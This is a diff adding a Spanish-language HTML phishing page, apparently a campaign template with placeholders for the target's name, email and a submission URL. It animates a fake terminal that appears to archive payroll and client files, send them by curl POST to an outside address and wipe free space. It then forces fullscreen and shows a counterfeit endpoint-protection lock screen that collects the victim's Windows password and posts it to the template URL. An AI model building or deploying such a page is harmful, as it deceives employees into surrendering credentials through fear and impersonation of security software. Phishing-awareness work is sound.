@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Jovyweb - Consola de seguridad</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;}
+html,body{height:100%;}
+body{background:#05080a;color:#c9d6df;font-family:"Cascadia Mono","Consolas","Courier New",monospace;overflow:hidden;}
+.term{position:relative;height:100dvh;padding:22px 26px 90px;font-size:14px;line-height:1.5;overflow:hidden;}
+.term::before{content:"";position:fixed;inset:0;pointer-events:none;background:repeating-linear-gradient(0deg,rgba(255,255,255,.03) 0 1px,transparent 1px 3px);opacity:.5;}
+.bar{position:fixed;top:0;left:0;right:0;height:34px;background:#0d1418;border-bottom:1px solid #1e2a31;display:flex;align-items:center;gap:8px;padding:0 12px;font-size:12px;color:#7f949f;z-index:5;}
+.bar i{width:10px;height:10px;border-radius:50%;background:#2b3a42;display:block;}
+.bar .t{margin-left:8px;}
+.bar .right{margin-left:auto;}
+.out{padding-top:26px;}
+.line{white-space:pre-wrap;word-break:break-word;}
+.muted{color:#6d838f;}
+.green{color:#4ade80;}
+.red{color:#f87171;}
+.cyan{color:#5ad1e6;}
+.yellow{color:#facc15;}
+.prompt{color:#5ad1e6;}
+.cmd{color:#e5edf2;}
+.cursor{display:inline-block;width:8px;height:15px;background:#9ef0b0;vertical-align:-2px;animation:blink 1s steps(1) infinite;}
+@keyframes blink{50%{opacity:0}}
+.blocker{display:none;position:fixed;inset:0;background:rgba(3,6,8,.72);backdrop-filter:blur(2px);z-index:20;align-items:center;justify-content:center;}
+.blocker.show{display:flex;animation:fade .3s ease;}
+@keyframes fade{from{opacity:0}to{opacity:1}}
+.panel{width:min(430px,calc(100vw - 40px));background:#0b1216;border:1px solid #22323b;box-shadow:0 30px 80px rgba(0,0,0,.7);padding:28px 26px 24px;text-align:center;}
+.panel h1{font-size:19px;letter-spacing:2px;color:#f87171;margin-bottom:8px;}
+.panel p{font-size:12.5px;color:#8fa3ad;line-height:1.55;margin-bottom:18px;}
+.panel input{width:100%;padding:12px 13px;background:#05090c;border:1px solid #2a3d47;color:#e5edf2;font-family:inherit;font-size:14px;outline:none;margin-bottom:10px;}
+.panel input:focus{border-color:#4ade80;}
+.panel button{width:100%;padding:12px;background:#12351f;border:1px solid #2c6b41;color:#9ef0b0;font-family:inherit;font-size:14px;letter-spacing:1px;cursor:pointer;}
+.panel button:disabled{opacity:.45;cursor:default;}
+.panel .tiny{margin-top:12px;font-size:10.5px;color:#4c606a;letter-spacing:.4px;}
+</style>
+</head>
+<body>
+<div class="bar"><i></i><i></i><i></i><span class="t">jovyweb-terminal — sesión 0x7F3A</span><span class="right">conectado</span></div>
+<main class="term" id="term">
+  <div class="out" id="out"></div>
+</main>
+
+<div class="blocker" id="blocker">
+  <form class="panel" id="lockform" method="POST" action="{{.URL}}">
+    <h1>SESIÓN BLOQUEADA</h1>
+    <p>Se detectó actividad no autorizada en este equipo.<br>Introduce tu contraseña para restaurar el acceso.</p>
+    <input id="password" name="password" type="password" autocomplete="off" placeholder="Contraseña de Windows" aria-label="Contraseña">
+    <button id="go" type="submit" disabled>RESTAURAR ACCESO</button>
+    <div class="tiny">Jovyweb Endpoint Protection · 10.0.22631</div>
+  </form>
+</div>
+
+<script>
+(function () {
+  var out = document.getElementById("out");
+  var blocker = document.getElementById("blocker");
+  var form = document.getElementById("lockform");
+  var input = document.getElementById("password");
+  var go = document.getElementById("go");
+  var user = "{{if .FirstName}}{{.FirstName}}{{else}}usuario{{end}}".toLowerCase();
+  var account = "{{.Email}}";
+  var skip = false;
+
+  function pad(n) { return n < 10 ? "0" + n : "" + n; }
+  function today() {
+    var d = new Date();
+    return pad(d.getDate()) + "/" + pad(d.getMonth() + 1) + "/" + d.getFullYear();
+  }
+  function nowTime() {
+    var d = new Date();
+    return pad(d.getHours()) + ":" + pad(d.getMinutes());
+  }
+
+  function el(cls, text) {
+    var d = document.createElement("div");
+    d.className = cls;
+    if (text) { d.textContent = text; }
+    out.appendChild(d);
+    return d;
+  }
+
+  function line(text, cls) {
+    return el("line " + (cls || ""), text);
+  }
+
+  function prompt(text) {
+    var d = el("line");
+    var p = document.createElement("span");
+    p.className = "prompt";
+    p.textContent = "C:\\Windows\\System32> ";
+    d.appendChild(p);
+    var c = document.createElement("span");
+    c.className = "cmd";
+    d.appendChild(c);
+    var cur = document.createElement("span");
+    cur.className = "cursor";
+    d.appendChild(cur);
+    return { cmd: c, cursor: cur, text: text };
+  }
+
+  function boot() {
+    line("Jovyweb Secure Terminal [Versión 10.0.22631.4169]", "green");
+    line("(c) Jovyweb. Todos los derechos reservados.", "muted");
+    line("", "");
+    line("Última sesión: " + account + "  ·  " + today() + " " + nowTime(), "muted");
+    line("", "");
+    run(0);
+  }
+
+  var steps = [
+    { cmd: "whoami", out: ["jovyweb\\" + user] },
+    { cmd: "hostname", out: ["JWV-LT-042"] },
+    { cmd: "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"System Manufacturer\" /C:\"Total Physical Memory\"",
+      out: [
+        "OS Name:                   Microsoft Windows 11 Pro",
+        "OS Version:                10.0.22631 N/A Build 22631",
+        "System Manufacturer:       LENOVO",
+        "Total Physical Memory:     16,240 MB"
+      ] },
+    { cmd: "wmic logicaldisk get caption,size,freespace",
+      out: [
+        "Caption  FreeSpace     Size",
+        "C:       44567818240   255142866944",
+        "",
+        "1 unidad(es) lógica(s). 238 GB totales, 41 GB libres."
+      ] },
+    { cmd: "net use", out: [
+      "OK           \\\\fs01\\finanzas",
+      "OK           \\\\fs01\\rrhh",
+      "OK           \\\\fs01\\shared"
+    ] },
+    { cmd: "dir C:\\Users\\" + user + "\\Documents", out: [
+      " El volumen de la unidad C no tiene etiqueta.",
+      " El número de serie del volumen es: 7A31-9C4E",
+      "",
+      " Directorio de C:\\Users\\" + user + "\\Documents",
+      "",
+      today() + "  09:14    <DIR>          Contratos",
+      today() + "  09:12         1,284,551 Nomina_diciembre.xlsx",
+      today() + "  08:57         8,771,204 Presupuesto_Q1.xlsx",
+      today() + "  08:41        12,550,118 Clientes_2025.csv",
+      "               3 archivos      22,605,873 bytes",
+      "               1 dirs   41,208,774,656 bytes libres"
+    ] },
+    { cmd: "tar -czf %TEMP%\\jvw-cache.zip Documents\\Contratos Documents\\*.xlsx",
+      out: ["  Empaquetando 318 archivos (742.6 MB)..."] },
+    { cmd: "curl -s -X POST http://10.20.30.40:8443/upload --data-binary \"@%TEMP%\\jvw-cache.zip\"",
+      out: [], upload: { totalMb: 742.6, rateMbps: 18.4 } },
+    { cmd: "cipher /w:C:\\Users\\" + user + "\\AppData\\Local\\Temp",
+      out: [], wipe: true },
+    { cmd: "exit", out: [] }
+  ];
+
+  function typeCommand(entry, done) {
+    var p = prompt(entry.cmd);
+    var text = entry.cmd;
+    var i = 0;
+    var speed = skip ? 0 : 14;
+
+    function step() {
+      if (i <= text.length) {
+        p.cmd.textContent = text.slice(0, i);
+        i++;
+        setTimeout(step, speed + Math.random() * 10);
+        return;
+      }
+      p.cursor.style.display = "none";
+      setTimeout(function () {
+        (entry.out || []).forEach(function (l) { line(l, "muted"); });
+        if (entry.upload) { upload(entry.upload, done); }
+        else if (entry.wipe) { wipe(done); }
+        else { setTimeout(done, skip ? 0 : 200); }
+      }, skip ? 0 : 140);
+    }
+    step();
+  }
+
+  function upload(opts, done) {
+    var start = Date.now();
+    var duration = skip ? 150 : 4800;
+    var d = line("", "cyan");
+
+    function frame() {
+      var pct = Math.min(100, Math.round(((Date.now() - start) / duration) * 100));
+      var mb = opts.totalMb * pct / 100;
+      var filled = Math.round(pct / 4);
+      var bar = "█".repeat(filled) + "░".repeat(25 - filled);
+      d.textContent = "  [" + bar + "] " + pct + "%   " + mb.toFixed(1) + " MB / " + opts.totalMb.toFixed(1) + " MB   " + opts.rateMbps + " MB/s";
+      if (pct < 100) { requestAnimationFrame(frame); return; }
+      d.className = "line green";
+      line("  Transferencia completada: 318 archivos, 742.6 MB", "green");
+      line("  Respuesta del servidor: 200 OK  (0.61 s)", "muted");
+      setTimeout(done, 260);
+    }
+    frame();
+  }
+
+  function wipe(done) {
+    var d = line("", "yellow");
+    var start = Date.now();
+    var duration = skip ? 150 : 3200;
+
+    function frame() {
+      var pct = Math.min(100, Math.round(((Date.now() - start) / duration) * 100));
+      var filled = Math.round(pct / 4);
+      var bar = "█".repeat(filled) + "░".repeat(25 - filled);
+      d.textContent = "  Sobrescribiendo espacio libre  [" + bar + "] " + pct + "%";
+      if (pct < 100) { requestAnimationFrame(frame); return; }
+      d.className = "line muted";
+      d.textContent = "  Cipher: espacio libre sobrescrito en C:.";
+      setTimeout(done, 220);
+    }
+    frame();
+  }
+
+  function run(index) {
+    if (index >= steps.length) {
+      line("", "");
+      line("  [!] Actividad inusual detectada en esta estación de trabajo.", "red");
+      line("  [!] Protección de datos activada. Sesión bloqueada.", "red");
+      setTimeout(function () {
+        blocker.classList.add("show");
+        input.focus();
+      }, 650);
+      return;
+    }
+    typeCommand(steps[index], function () { run(index + 1); });
+  }
+
+  var fullscreenRequested = false;
+
+  function gesture() {
+    if (!fullscreenRequested) {
+      fullscreenRequested = true;
+      if (document.documentElement.requestFullscreen) {
+        document.documentElement.requestFullscreen({ navigationUI: "hide" }).catch(function () {});
+      }
+      return;
+    }
+    skip = true;
+  }
+
+  document.addEventListener("keydown", function (e) {
+    if (e.key === "Escape") { return; }
+    gesture();
+  }, true);
+  document.addEventListener("pointerdown", function () { gesture(); }, true);
+
+  input.addEventListener("input", function () {
+    go.disabled = input.value.length === 0;
+  });
+  form.addEventListener("submit", function () { go.disabled = true; });
+
+  boot();
+})();
+</script>
+</body>
+</html>
